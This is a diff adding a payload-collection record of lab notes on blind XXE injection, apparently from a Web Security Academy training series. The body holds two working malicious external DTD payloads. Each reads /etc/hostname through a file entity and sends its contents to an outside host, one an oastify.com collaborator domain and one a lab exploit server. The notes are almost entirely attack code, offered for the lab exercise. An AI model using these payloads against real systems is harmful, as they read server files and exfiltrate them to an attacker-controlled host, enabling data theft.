@@ -1,0 +1,39 @@
+id: wsa/xxe-injection/lab-05/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-05/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xxe-injection/lab-05/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 58d68550b4fd7f740cd2332f447b9ec477e6d42fdf853c0d73e2514b831ba4ad
+ingest_hash: 0631fb918d9147c41dad32ae895d531783a03e80824777d760f89ee110616b02
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab 5 - Exploiting blind XXE to exfiltrate data using a malicious external DTD
+
+  Target Goal - Exploit XXE injection to exfiltrate the content of the /etc/hostname file.
+
+  Analysis:
+
+  Burp Collaborator
+  ------------------
+
+  <!ENTITY % file SYSTEM "file:///etc/hostname">
+  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://8bkjkzuczie7f8yiooilk6010s6iu7.oastify.com/?X=%file;'>">
+  %eval;
+  %exfil;
+
+  Without Burp Collaborator
+  -------------------------
+
+  <!ENTITY % file SYSTEM "file:///etc/hostname">
+  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://exploit-0a36000204174338c4c637de0106008f.exploit-server.net/?X=%file;'>">
+  %eval;
+  %exfil;
